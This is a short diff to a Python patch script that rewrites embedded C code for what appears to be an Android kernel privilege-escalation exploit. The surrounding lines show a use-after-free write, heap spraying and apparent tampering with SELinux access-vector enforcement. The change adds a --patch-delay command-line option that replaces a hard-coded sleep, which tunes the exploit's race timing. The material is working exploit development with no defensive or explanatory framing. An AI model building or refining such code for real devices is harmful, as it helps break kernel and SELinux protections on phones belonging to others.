@@ -755,7 +755,7 @@ AVC_PARENT = r'''    int avc_ok = 0;
 
             (void)direct_uaf_write(rb.cand[ci] + 28, spray_n, spread_ms);
             spray_drain();
-            usleep(30000);
+            usleep(patch_delay_ms * 1000);
             if (write(go, "R", 1) != 1)
                 break;
             if (read_full(st, &enf, sizeof(enf)) != 0)
@@ -1503,6 +1503,24 @@ def main():
         unlink("/data/local/tmp/go.flag");"""
     if text.count(_keep_old) == 1:
         text = text.replace(_keep_old, _keep_new)
+
+    # patch-delay: add patch_delay_ms default + --patch-delay parse
+    _pd_old = """    long spray_n = 4096, spread_ms = 300;
+    int cpu = 0;"""
+    _pd_new = """    long spray_n = 4096, spread_ms = 300;
+    long patch_delay_ms = 30;
+    int cpu = 0;"""
+    if text.count(_pd_old) == 1:
+        text = text.replace(_pd_old, _pd_new)
+
+    _syms_old = """        else if (!strcmp(argv[i], "--syms") && i + 1 < argc)
+            syms = argv[++i];"""
+    _syms_new = """        else if (!strcmp(argv[i], "--syms") && i + 1 < argc)
+            syms = argv[++i];
+        else if (!strcmp(argv[i], "--patch-delay") && i + 1 < argc)
+            patch_delay_ms = atol(argv[++i]);"""
+    if text.count(_syms_old) == 1:
+        text = text.replace(_syms_old, _syms_new)
 
     open(path, "w").write(text)
 
